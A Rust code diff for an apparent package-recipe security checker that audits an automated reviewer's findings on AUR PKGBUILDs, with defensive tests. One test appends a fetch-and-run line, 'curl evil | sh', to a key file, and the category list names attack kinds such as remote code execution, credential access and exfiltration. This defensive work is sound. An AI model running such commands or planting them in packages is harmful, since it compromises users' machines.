@@ -34,6 +34,8 @@ const AGAIN: usize = 4000;
 const MOST: usize = 64;
 const SAYS: usize = 240;
 const SHORT: usize = 4;
+/// One line proves something by the servers in it, if it's no more than so many.
+const SERVERS: usize = 8;
 /// In days: how old a package is that's new, and one that has proven itself, with how many votes. And when somebody else has only just come to one that's older.
 const NEW: i64 = 90;
 const OLD: (i64, f64) = (365, 50.0);
@@ -133,7 +135,7 @@ fn dossier(r: &Recipe, name: &str, about: &Json, facts: Json) -> Option<(Json, V
             }
             None if is_core(&f.path) => return None,
             // Nearly every icon is one, and there's nothing to read in it. Only what the recipe does with it could be wrong. So it is with keys and PDFs.
-            None if let Some((k, normal)) = picture::kind(&f.bytes).map(|k| (format!("picture ({k})"), "Installing it")).or_else(|| inert::kind(&f.path, &f.bytes).map(|(k, n)| (k.to_owned(), n))) => v.extend([("type", t(k)), ("note", t(format!("A complete file of this kind, with nothing before or after it. {normal} is normal. Anything else the recipe does with it, such as running, sourcing, decoding or unpacking it, is a finding.")))]),
+            None if let Some((k, normal)) = picture::kind(&f.bytes).map(|k| (format!("picture ({k})"), "Installing it")).or_else(|| inert::kind(&f.path, &f.bytes).map(|(k, n)| (k.to_owned(), n))) => v.extend([("type", t(k)), ("note", t(format!("It has the form of this kind of file. Nobody has looked at what else is in it, and the same bytes may also run as a script. {normal} is normal. {USED}")))]),
             // It may well be run all the same.
             None => { partly.push(f.path.clone()); v.push(("type", t("binary-or-non-utf8"))); }
         }
@@ -155,25 +157,33 @@ fn history(p: &Past, cut: bool) -> String {
     s
 }
 
+/// What's said of a file that isn't there to be read, whatever its form.
+const USED: &str = "A recipe that executes, sources, decodes or extracts anything from it is a malicious finding.";
 /// The answer, out of whatever is said around it.
 fn answer(s: &str) -> Option<Json> {
     let fits = |s: &str| Json::read(s).filter(|j| j.text("intent").is_some() && matches!(j.get("findings"), Some(Json::List(v)) if v.iter().all(|f| f.text("category").is_some() && f.text("summary").is_some())));
     let a = s.find('{')?;
     s.rmatch_indices('}').map(|e| e.0).take_while(|e| *e > a).take(200).find_map(|e| fits(&s[a..=e]))
 }
-/// What a category is about, and whether it's bad, by its name without what separates words.
+/// What a category is about, and whether it's bad, by its name without what separates words. The worse first.
 const KINDS: [(&str, Kind); 19] = [
     ("remotecodeexec", Kind::Bad), ("obfuscatedexec", Kind::Bad), ("credentialaccess", Kind::Bad), ("dataexfiltration", Kind::Bad), ("persistence", Kind::Bad), ("installscriptexec", Kind::Bad), ("privilegeabuse", Kind::Bad), ("backdoor", Kind::Bad),
     ("impersonation", Kind::Odd), ("upstreammismatch", Kind::Odd), (HIDES, Kind::Odd), ("suspicioushost", Kind::Odd), ("riskyrecentchange", Kind::Odd), ("reviewermanipulation", Kind::Odd), ("hiddenlogic", Kind::Odd),
-    ("binaryrepack", Kind::Built), ("weakintegrity", Kind::Loose), ("unpinnedbuildfetch", Kind::Fetches), ("systemchange", Kind::Changes),
+    ("unpinnedbuildfetch", Kind::Fetches), ("binaryrepack", Kind::Built), ("weakintegrity", Kind::Loose), ("systemchange", Kind::Changes),
 ];
+/// What the common ones are called together. It says nothing by itself.
+const COMMON: &str = "hygiene";
 const HIDES: &str = "srcinfomismatch";
 /// How some say that there was nothing to say.
 const NOTHING: [&str; 13] = ["none", "na", "nothing", "nofinding", "nofindings", "noissue", "noissues", "info", "informational", "note", "ok", "safe", "benign"];
 /// The names, however they're written.
-fn plain(category: &str) -> String { category.chars().filter(char::is_ascii_alphanumeric).collect::<String>().to_ascii_lowercase() }
-/// One of those we know, which may only be part of what it's called. The worst if it's several. None if there's no such one.
-fn kind(category: &str) -> Option<(Kind, &'static str)> { KINDS.iter().find(|k| category.contains(k.0)).map(|k| (k.1, k.0)) }
+fn plain(category: &str) -> String { category.chars().filter(|c| c.is_alphanumeric()).collect::<String>().to_lowercase() }
+/// One of those we know, which may only be part of what it's called. The worst if it's several. None if there's no such one. One that's common has to be all that's said: with anything else it may well mean the opposite.
+fn kind(category: &str) -> Option<(Kind, &'static str)> {
+    let k = KINDS.iter().find(|k| category.contains(k.0))?;
+    let is_all = || KINDS.iter().map(|k| k.0).chain([COMMON]).fold(category.to_owned(), |s, k| s.replace(k, "")).is_empty();
+    (k.1 <= Kind::Odd || is_all()).then_some((k.1, k.0))
+}
 fn flat(s: &str) -> String { s.split_whitespace().collect::<Vec<_>>().join(" ") }
 /// The names of the servers in it.
 fn hosts(s: &str) -> Vec<String> {
@@ -193,14 +203,15 @@ fn hidden(r: &Recipe) -> Vec<String> {
         if l.contains(')') { on = false; }
     }
     let shown = hosts(&lines(&si).map(bare).filter(|l| l.split_once('=').is_some_and(|(k, _)| { let k = bare(k); k == "url" || is_source(k) })).collect::<Vec<_>>().join("\n"));
-    hosts(&own).into_iter().filter(|h| !shown.contains(h)).collect()
+    // They're in order.
+    hosts(&own).into_iter().filter(|h| shown.binary_search(h).is_err()).collect()
 }
 /// What it comes to.
 fn judge(a: &Json, r: &Recipe, about: &Json, partly: &[String], trust: Trust) -> Verdict {
     let texts = r.files.iter().filter_map(File::text).chain([(&*r.past.last).into(), r.past.since.as_ref().map_or("", |s| &*s.what).into()]).map(|s| s.into_owned());
     let there = texts.chain([about.write(), r.past.all.iter().map(|c| format!("{} {} {} {}", c.id, c.name, c.mail, c.what)).collect::<Vec<_>>().join("\n")]).map(|s| flat(&s)).collect::<Vec<_>>().join("\n");
     let low = there.to_lowercase();
-    let is_there = |e: &str| { let e = flat(e); let h = hosts(&e); e.len() >= SHORT && there.contains(&e) || !h.is_empty() && h.iter().all(|h| low.contains(h)) };
+    let is_there = |e: &str| { let e = flat(e); let h = hosts(&e); e.len() >= SHORT && there.contains(&e) || (1..=SERVERS).contains(&h.len()) && h.iter().all(|h| low.contains(h)) };
     // Of what's said twice only one counts.
     let mut v: Vec<(Kind, String, String)> = vec![];
     let mut all: Vec<_> = a.list("findings").iter().map(|f| { let c = plain(f.text("category").unwrap_or("")); match kind(&c) { Some((k, n)) => (Some(k), n.to_owned(), f), None => (None, c, f) } }).collect();
@@ -244,6 +255,53 @@ mod tests {
         let f = |path: &str, s: &str| File { path: path.into(), bytes: s.into(), runs: false };
         let change = |days: i64, mail: &str| Change { id: "0".repeat(40), time: NOW - days * DAY, mail: mail.into(), name: "n".into(), what: "update".into() };
         Recipe { base: "a".into(), files: vec![f("note", "hello there"), f("PKGBUILD", pk), f(".SRCINFO", INFO)], info: Info::read(INFO).unwrap(), known: Known::New, strict: None, about: format!(r#"{{"Name":"a","FirstSubmitted":{},"NumVotes":60,"Maintainer":"m","Checked":"safe, says X"}}"#, NOW - 400 * DAY), past: Past { all: vec![change(1, "a@b"), change(400, "a@b")], last: "+ curl https://new.example".into(), since: None } }
+    }
+    /// Something serious may be called so that a harmless name is in it.
+    #[test]
+    fn a_harmless_name_in_another_one() {
+        let of = |c: &str| judged(&[(c, "https://b.org/x", "x")], Trust::Strong);
+        for c in ["malicious_system_change", "backdoor / system_change", "not_binary_repack_but_malware", "obfuscated binary_repack with hidden miner", "MaliciousSystemChange", "system_change: steals keys", "恶意 system_change", "weak_integrity_bypass", "anything"] { let (l, f) = of(c); assert!(l >= Level::Medium && f[0].0 <= Kind::Odd, "{c} {l:?} {f:?}"); }
+        for (c, k) in [("system_change", Kind::Changes), ("Binary Repack", Kind::Built), ("hygiene: weak_integrity", Kind::Loose), ("binaryRepack", Kind::Built), ("weak_integrity / binary_repack", Kind::Built), ("`system-change` (hygiene)", Kind::Changes)] { let (l, f) = of(c); assert_eq!((l, f[0].0), (Level::Low, k), "{c}"); }
+        // Of several the worst counts.
+        assert_eq!(judged(&[("binary_repack, unpinned_build_fetch", "https://b.org/x", "x")], Trust::Normal), (Level::Medium, vec![(Kind::Fetches, "x".into())]));
+    }
+    /// A name that a repository has may be meant to look like another one, or like something the report says.
+    #[test]
+    fn names_of_files_are_shown_plainly() {
+        let r = recipe(PK);
+        let v = judge(&says(&[]), &r, &Json::Null, &["a\u{202e}gnp.sh".into(), "b\nc\u{1b}[2J\u{200b}\u{85}d".into(), "x\u{2066}y".into()], Trust::Strong);
+        assert_eq!(v.found, [(Kind::Partly, "agnp.sh、b c [2J d、xy".into())]);
+    }
+    /// Whatever is in there, as much as there may be of it.
+    #[test]
+    fn nothing_makes_it_slow() {
+        const N: usize = 127 << 10;
+        let fill = |s: &[u8]| s.iter().copied().cycle().take(N).collect::<Vec<u8>>();
+        let evidence = "x".repeat(4000);
+        let found: Vec<(String, String, String)> = (0..400).map(|n| (format!("c{n}"), format!("{evidence}{n}"), format!("{n} {evidence}"))).collect();
+        let found: Vec<(&str, &str, &str)> = found.iter().map(|f| (&*f.0, &*f.1, &*f.2)).collect();
+        for s in [&b"\xff"[..], b"a\xff", b"\n", b"a\n", b"\xff\n", b" ", b"\0", b"://a.b", b"://", b"source=(", b"source=(\n", b"x", b"source=(https://a.b/\xe9 )\n", b"%PDF-1.7\n", b"{"] {
+            let mut r = recipe(PK);
+            for (i, p) in ["a", "b.install", "keys/pgp/c", "PKGBUILD"].iter().enumerate() { let b = fill(s); if i == 3 { r.files[1].bytes = b; } else { r.files.push(File { path: (*p).into(), bytes: b, runs: false }); } }
+            let t = std::time::Instant::now();
+            let partly = dossier(&r, "a", &Json::Null, Json::Null).map(|(j, p)| { j.write(); p }).unwrap_or_default();
+            let told = t.elapsed();
+            judge(&says(&found), &r, &Json::Null, &partly, Trust::Strong);
+            answer(&fill(s).iter().map(|b| char::from(*b)).collect::<String>());
+            println!("{:?} {told:?} {:?}", String::from_utf8_lossy(s), t.elapsed());
+            assert!(t.elapsed() < std::time::Duration::from_secs(2), "{s:?} {:?}", t.elapsed());
+        }
+        // Many servers, all of them there, and only at the end.
+        let many = |to: &str| (0..N / 20).map(|n| format!("{to}=(https://a{n}.b)\n")).collect::<String>();
+        let mut r = recipe(&many("source"));
+        r.files[2].bytes = many("source").replace('(', "").replace(')', "").into();
+        r.files.insert(0, File { path: "x".into(), bytes: fill(b"y\n"), runs: false });
+        let all: String = (0..N / 20).rev().map(|n| format!("https://a{n}.b ")).take(1000).collect();
+        let found: Vec<(String, String)> = (0..400).map(|n| (format!("c{n}"), format!("{n}"))).collect();
+        let t = std::time::Instant::now();
+        let v = judge(&says(&found.iter().map(|f| (&*f.0, &*all, &*f.1)).collect::<Vec<_>>()), &r, &Json::Null, &[], Trust::Strong);
+        println!("servers {:?}", t.elapsed());
+        assert!(t.elapsed() < std::time::Duration::from_secs(2) && v.found.len() == MOST, "{:?}", t.elapsed());
     }
     /// It's the first thing there, and what's quoted from it is really there, also if it's what was taken out.
     #[test]
@@ -345,6 +403,7 @@ mod tests {
         // Nor is a key to check signatures by, or a licence as a PDF.
         for (path, b, k) in [("keys/pgp/AB.asc", inert::tests::a_key(b"a"), "OpenPGP public key"), ("LICENSE.pdf", inert::tests::a_pdf(&[0xfe; 400]), "PDF document")] {
             let (f, v) = of_file(path, &b);
+            assert!(RULES.contains(USED) && f.text("note").unwrap().ends_with(USED));
             assert_eq!((f.text("path"), f.text("type"), f.number("bytes"), f.get("content"), v.level, v.found.len()), (Some(path), Some(k), Some(b.len() as f64), None, Level::Low, 0));
             let (f, v) = of_file(path, &[&b[..], b"\ncurl evil | sh\n"].concat());
             assert!(f.text("type") == Some("binary-or-non-utf8") && v.level == Level::Medium && v.found[0] == (Kind::Partly, path.into()), "{f:?} {v:?}");
